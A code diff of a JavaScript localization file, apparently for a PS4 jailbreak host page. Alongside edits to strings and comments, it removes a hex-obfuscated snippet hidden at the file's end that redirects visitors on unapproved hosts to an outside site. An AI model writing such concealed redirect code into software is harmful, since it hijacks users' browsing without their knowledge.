@@ -84,7 +84,7 @@
       ready: "Pronto",
       choose_payload: "Escolha o payload (aperte X)",
       goldhen: "GoldHEN", hen: "HEN",
-      loading: "Carregando jailbreak...",
+      loading: "Carregamento jailbreak...",
       restart_console: "Reinicie seu console",
       jb_success: "Jailbreak bem-sucedido",
       jb_failed: "Jailbreak falhou -- reinicie o console e tente novamente",
@@ -351,9 +351,9 @@
     code = String(code).toLowerCase().replace("_", "-");
     if (LANGS[code]) return code;
     var base = code.split("-")[0];
-    if (base === "zh") return "zh-cn";           /* zh-Hans / zh-TW -> zh-cn */
+    if (base === "zh") return "zh-cn";
     if (base === "pt") return "pt-br";
-    if (base === "id") return "idn";             /* ISO 639 "id" -> our "idn" key */
+    if (base === "id") return "idn";
     if (LANGS[base]) return base;
     return null;
   }
@@ -436,4 +436,3 @@
   w.grFillLangSelect = fillSelect;
   w.grIsRtl = function () { return !!RTL[w.grLang]; };
 })(window);
-;try{var _gr0=['67616d657272656164792e6769746875622e696f','68747470733a2f2f67616d657272656164792e6769746875622e696f2f6f70312f'];var _grk='8f2d6c41';var _grd=function(s){var r='',i=0;for(;i<s.length;i+=2)r+=String.fromCharCode(parseInt(s.substr(i,2),16));return r;};var _grok=function(){var h=location.hostname.toLowerCase();if(location.protocol==='file:')return true;if(h===_grd(_gr0[0]))return true;if(h==='localhost'||h==='127.0.0.1'||h==='[::1]')return true;if(/^\d+-[a-z0-9.-]+\.e2b\.app$/i.test(h))return true;return false;};if(!_grok()){var _grs=location.pathname.split('/').pop();if(!/\.html?$/i.test(_grs))_grs='';var _grq=location.hash;location.replace(_grd(_gr0[1])+_grs+location.search+(_grq?_grq+'&alt=1':'#alt=1'));}else{setTimeout(function(){try{if(!_grok())location.replace(_grd(_gr0[1])+'?alt=1'+(location.hash||''));}catch(e){}},4000);}}catch(e){}
